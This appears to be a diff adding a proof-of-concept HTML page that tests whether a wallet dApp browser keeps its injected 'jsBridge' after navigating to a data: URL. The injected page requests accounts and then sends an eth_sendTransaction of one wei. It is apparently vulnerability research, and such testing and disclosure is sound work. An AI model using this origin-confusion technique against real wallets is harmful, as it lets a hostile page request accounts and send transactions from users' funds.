@@ -1,0 +1,18 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>poc26 data url</title></head>
+<body>
+<h3>poc26 — navigate the dApp browser to a data: URL</h3>
+<pre id="log"></pre>
+<script>
+const log = (m) => { document.getElementById("log").textContent += m + "\n"; };
+log("origin=" + location.origin + " bridge=" + typeof window.jsBridge);
+setTimeout(function () {
+  const html = '<h1>data page</h1><pre id="l"></pre><script>' +
+    'document.getElementById("l").textContent = "origin=" + location.origin + " bridge=" + typeof window.jsBridge;' +
+    'setTimeout(function(){ jsBridge.postEvmMessage(JSON.stringify({id:2701,method:"eth_requestAccounts",params:[]})); }, 500);' +
+    'setTimeout(function(){ jsBridge.postEvmMessage(JSON.stringify({id:2702,method:"eth_sendTransaction",params:[{from:"0xB849E24167c39F2e78c632E556ad5A7323721ff8",to:"0x1111111111111111111111111111111111112222",value:"0x1"}]})); }, 2000);' +
+    '<\/script>';
+  location.href = "data:text/html," + encodeURIComponent(html);
+}, 1000);
+</script>
+</body></html>
